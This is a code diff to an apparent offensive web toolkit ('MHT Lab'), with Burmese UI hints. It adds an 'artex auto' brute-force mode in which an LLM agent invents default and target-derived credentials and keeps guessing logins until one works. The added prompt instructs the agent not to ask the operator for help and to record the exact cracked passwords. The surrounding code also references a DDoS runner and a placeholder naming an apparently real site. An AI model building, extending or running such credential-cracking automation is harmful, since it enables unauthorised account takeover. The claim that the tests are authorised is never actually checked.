@@ -1513,8 +1513,9 @@ PAGE = r"""<!DOCTYPE html>
           <option value="local">local — fast HTTP engine</option>
           <option value="artex">artex — ARTEX agent (LLM driven)</option>
           <option value="hybrid">hybrid — local engine → ARTEX verify</option>
+          <option value="artex_auto">artex auto — ARTEX ကိုယ်တိုင် username/password ဖန်တီးစမ်း</option>
         </select>
-        <div class="hint" id="bfengineHint">local: site server ကနေ တိုက်ရိုက် — မြန်၊ bulk အတွက်။ artex: VPS sandbox worker က run တယ် — success detection / CSRF / form logic ကို agent က ဆင်ခြင်တွေးတယ်၊ နှေးတယ်၊ LLM token ကုန်တယ်။ hybrid: local engine က wordlist အကုန် မြန်မြန် စမ်းပြီး hit တွေ့ရင် ARTEX agent ကို verify + finding မှတ်ခိုင်းတယ် — hit မတွေ့ရင် ARTEX task မဖန်တီးဘူး။ account တစ်ခုအတွက် password တစ်ခုမှန်သွားရင် အဲ့ account ရဲ့ ကျန်တဲ့ password တွေကို ကျော်ပြီး ဆက်မစမ်းတော့ဘူး (မှန်တဲ့ username : password ကို credentials_found မှာ မှတ်ထားတယ်)။</div>
+        <div class="hint" id="bfengineHint">local: site server ကနေ တိုက်ရိုက် — မြန်၊ bulk အတွက်။ artex: VPS sandbox worker က run တယ် — success detection / CSRF / form logic ကို agent က ဆင်ခြင်တွေးတယ်၊ နှေးတယ်၊ LLM token ကုန်တယ်။ hybrid: local engine က wordlist အကုန် မြန်မြန် စမ်းပြီး hit တွေ့ရင် ARTEX agent ကို verify + finding မှတ်ခိုင်းတယ် — hit မတွေ့ရင် ARTEX task မဖန်တီးဘူး။ account တစ်ခုအတွက် password တစ်ခုမှန်သွားရင် အဲ့ account ရဲ့ ကျန်တဲ့ password တွေကို ကျော်ပြီး ဆက်မစမ်းတော့ဘူး (မှန်တဲ့ username : password ကို credentials_found မှာ မှတ်ထားတယ်)။ artex auto: wordlist မထည့်ဘဲ ARTEX agent ကိုယ်တိုင် login page ကို ကြည့်ပြီး default/weak username+password တွေကို ဖန်တီးစမ်းတယ် — တစ်ခုမှန်‌သွားတာနဲ့ ရပ်ပြီး finding + သက်သေ traffic မှတ်တယ် (၃–၆ မိနစ်လောက် ကြာနိုင်တယ်)။</div>
 
         <div class="row">
           <div>
@@ -1528,11 +1529,17 @@ PAGE = r"""<!DOCTYPE html>
           <div><label>Delay (s)</label><input id="delay" type="number" value="0" step="0.1" min="0"></div>
         </div>
 
-        <label>Usernames — တစ်ကြောင်းတစ်ယောက်</label>
+        <label id="usersLbl">Usernames — တစ်ကြောင်းတစ်ယောက်</label>
         <textarea id="users" placeholder="admin&#10;moehtetthar5" spellcheck="false"></textarea>
 
-        <label>Passwords — တစ်ကြောင်းတစ်ခု</label>
+        <label id="passesLbl">Passwords — တစ်ကြောင်းတစ်ခု</label>
         <textarea id="passes" placeholder="123456&#10;password&#10;admin" spellcheck="false"></textarea>
+
+        <div id="autoHintWrap" style="display:none">
+          <label>Context hints (optional) — site/company name, owner, သင်သိထားတဲ့ အချက်အလက်</label>
+          <input id="autohint" placeholder="ဥပမာ: socialfastmm.com · owner moehtetthar · 2026 · admin panel" spellcheck="false">
+          <div class="hint">artex auto မှာ ARTEX ကို ဒီအချက်တွေကနေ username/password တွေ ဖန်တီးခိုင်းတယ်။ Usernames / Passwords အကွက်တွေက seed (အရင်စမ်းရမဲ့) စာရင်းအဖြစ်လည်း ထည့်လို့ရတယ် — ဗလာထားလည်း ရတယ်။</div>
+        </div>
 
         <div class="row">
           <div><label>Threads</label><input id="bthreads" type="number" value="5" min="1" max="100"></div>
@@ -1812,6 +1819,13 @@ $('runDdos').onclick = async () => {
   else { $('stopBtn').disabled = false; }
 };
 
+$('bfengine').onchange = () => {
+  const auto = $('bfengine').value === 'artex_auto';
+  $('autoHintWrap').style.display = auto ? '' : 'none';
+  $('usersLbl').textContent = auto ? 'Usernames — seed hints (optional)' : 'Usernames — တစ်ကြောင်းတစ်ယောက်';
+  $('passesLbl').textContent = auto ? 'Passwords — seed hints (optional)' : 'Passwords — တစ်ကြောင်းတစ်ခု';
+};
+
 $('runBrute').onclick = async () => {
   const cfg = {
     url: $('burl').value.trim(),
@@ -1829,8 +1843,15 @@ $('runBrute').onclick = async () => {
     verify_tls: false
   };
   if(!cfg.url) return alert('Login URL ထည့်ပါ');
-  if(!cfg.usernames.trim() || !cfg.passwords.trim()) return alert('username / password ထည့်ပါ');
   const engine = $('bfengine').value;
+  if(engine === 'artex_auto'){
+    const ax = await post('/api/artex/autocrack', Object.assign({}, cfg, {hint: $('autohint').value}));
+    if(!ax.ok){ return alert(ax.error || 'ARTEX error'); }
+    alert('ARTEX auto task #' + (ax.task && ax.task.id || '?') + ' ဖန်တီးပြီ — ARTEX ကိုယ်တိုင် username/password ဖန်တီးပြီး မမှန်မချင်း စမ်းမယ် — [ artex ] tab မှာ progress / findings ကြည့်ပါ' + (ax.scope_warning ? ('\n\n⚠ ' + ax.scope_warning) : ''));
+    showTab('artex');
+    return;
+  }
+  if(!cfg.usernames.trim() || !cfg.passwords.trim()) return alert('username / password ထည့်ပါ');
   if(engine === 'artex'){
     const ax = await post('/api/artex/spray', cfg);
     if(!ax.ok){ return alert(ax.error || 'ARTEX error'); }
@@ -3293,6 +3314,80 @@ def api_artex_spray():
                 delay, parsed.hostname or host,
             )
         ),
+        "timeout_seconds": timeout_s,
+    }
+    st, data = ARTEX.call("POST", "/api/tasks", body, timeout=20)
+    if st not in (200, 201):
+        msg = (data or {}).get("error") if isinstance(data, dict) else None
+        return jsonify({"ok": False, "error": msg or ("ARTEX HTTP %s" % st)}), 502
+    tid = (data or {}).get("id") if isinstance(data, dict) else None
+    scope_ok, scope_err = _artex_approve_scope(tid, parsed)
+    out = {"ok": True, "task": data}
+    if not scope_ok:
+        out["scope_warning"] = "ARTEX scope approve failed: %s" % (scope_err or "unknown")
+    return jsonify(out)
+
+
+@app.route("/api/artex/autocrack", methods=["POST"])
+def api_artex_autocrack():
+    """ARTEX invents candidate usernames/passwords itself and keeps guessing until one works."""
+    cfg = request.json or {}
+    url = (cfg.get("url") or "").strip()
+    if not url:
+        return jsonify({"ok": False, "error": "login url required"}), 400
+    parsed = urlparse(url if "://" in url else "http://" + url)
+    host = parsed.netloc or url
+    seeds_u = [u.strip() for u in (cfg.get("usernames") or "").splitlines() if u.strip()]
+    seeds_p = [p.strip() for p in (cfg.get("passwords") or "").splitlines() if p.strip()]
+    hint = (cfg.get("hint") or "").strip()[:1200]
+    try:
+        delay = max(0.0, float(cfg.get("delay") or 0))
+    except Exception:
+        delay = 0.0
+    marker = (cfg.get("success_marker") or "").strip()
+    uf = (cfg.get("user_field") or "").strip() or "auto-detect from the login form"
+    pf = (cfg.get("pass_field") or "").strip() or "auto-detect from the login form"
+    try:
+        timeout_s = int(cfg.get("timeout_seconds") or 0) or 480
+    except Exception:
+        timeout_s = 480
+
+    seed_lines = ""
+    if seeds_u or seeds_p:
+        seed_lines = (
+            "Operator seed hints — try these first, then expand on them: usernames (%d): %s; passwords (%d): %s.\n"
+            % (len(seeds_u), ", ".join(seeds_u[:40]) or "(none)", len(seeds_p), ", ".join(seeds_p[:60]) or "(none)")
+        )
+    hint_line = ("Operator context hints (use them to derive likely usernames/passwords): %s\n" % hint) if hint else ""
+
+    goal = (
+        "Perform an authorised weak-credential discovery test against the login endpoint %s.\n"
+        "You must invent the candidate usernames and passwords YOURSELF — the operator did not supply a wordlist, so keep guessing intelligently until a pair works or your candidate list is exhausted.\n"
+        "%s%s"
+        "Login form: user field = %s, password field = %s.\n"
+        "Method: start with a read-only GET of the login page (load the form — the platform requires a GET baseline before state-changing requests) and study it — form fields, CSRF token, HTML/JS/comments, visible usernames, product/company name, error messages. "
+        "Then build a ranked candidate list of at most 80 guesses: common defaults first (admin/admin, admin/password, admin/admin123, admin/123456, admin/12345678, admin/Admin@123, admin/P@ssw0rd, admin/admin@123, administrator/administrator, administrator/password, root/root, root/toor, test/test, guest/guest, demo/demo, user/user, manager/manager, staff/staff, plus those same passwords against any username found on the page); "
+        "then target-derived guesses (site/company/domain name and words from the page used as usernames and as passwords, combined with years 2024, 2025, 2026, digits 123, 1234, 1, and suffixes !, @, #, ., _ — e.g. <name>2026!, <Name>@123, <name>123); "
+        "then simple variations of any seed hints. "
+        "Run the guesses from ONE sandbox script (curl or python3 urllib) instead of one tool call per attempt — the sandbox has no direct network: curl/urllib honor HTTP(S)_PROXY, Python `requests` is NOT installed, raw sockets fail. Do not ask the operator for help. "
+        "Throttle: wait %ss between attempts; never exceed 5 requests/second.\n"
+        "Success detection: %s.\n"
+        "Skip solved accounts: as soon as one password succeeds for a username, stop testing that username and move on (do not keep guessing other passwords for it).\n"
+        "Record exactly ONE finding linked to the target asset (asset_ids) with the HTTP request/response evidence and its bound traffic_refs. "
+        "In the finding summary and evidence, explicitly state the exact username and the exact password of every pair that succeeded (write each as username / password followed by the HTTP status and the proof marker), list the guesses that were tried, and say how many failed. "
+        "If no guess succeeds after your candidate list is exhausted, still record ONE finding stating that no weak or default credentials were found in N attempts, linked to the asset with traffic_refs for the baseline GET and a few representative failed logins, then stop. "
+        "Record at most one finding. Stay strictly within %s; do not test other hosts or other attack classes."
+        % (
+            url, seed_lines, hint_line, uf, pf, delay,
+            ('the login response contains the success marker "%s" or otherwise proves a logged-in session' % marker)
+            if marker else "a logged-in session / redirect / different response from failed attempts",
+            parsed.hostname or host,
+        )
+    )
+    body = {
+        "name": "MHT Lab auto-crack · " + host,
+        "description": "Authorised credential guessing (agent-generated candidates) against %s launched from MHT Lab." % url,
+        "goal": goal,
         "timeout_seconds": timeout_s,
     }
     st, data = ARTEX.call("POST", "/api/tasks", body, timeout=20)
